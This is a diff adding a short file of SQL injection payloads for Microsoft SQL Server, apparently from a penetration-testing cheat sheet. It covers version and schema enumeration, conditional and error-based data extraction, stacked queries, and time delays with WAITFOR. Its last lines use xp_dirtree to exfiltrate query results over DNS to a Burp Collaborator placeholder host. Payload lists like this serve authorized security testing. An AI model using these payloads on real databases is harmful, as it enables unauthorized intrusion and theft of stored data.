@@ -1,0 +1,12 @@
+'foo'+'bar'
+SUBSTRING('foobar', 4, 2)
+--comment /*comment*/
+SELECT @@version
+SELECT * FROM information_schema.tables SELECT * FROM information_schema.columns WHERE table_name = 'TABLE-NAME-HERE'
+SELECT CASE WHEN (YOUR-CONDITION-HERE) THEN 1/0 ELSE NULL END
+SELECT 'foo' WHERE 1 = (SELECT 'secret') > Conversion failed when converting the varchar value 'secret' to data type int.
+QUERY-1-HERE; QUERY-2-HERE QUERY-1-HERE QUERY-2-HERE
+WAITFOR DELAY '0:0:10'
+IF (YOUR-CONDITION-HERE) WAITFOR DELAY '0:0:10'
+exec master..xp_dirtree '//BURP-COLLABORATOR-SUBDOMAIN/a'
+declare @p varchar(1024);set @p=(SELECT YOUR-QUERY-HERE);exec('master..xp_dirtree "//'+@p+'.BURP-COLLABORATOR-SUBDOMAIN/a"')
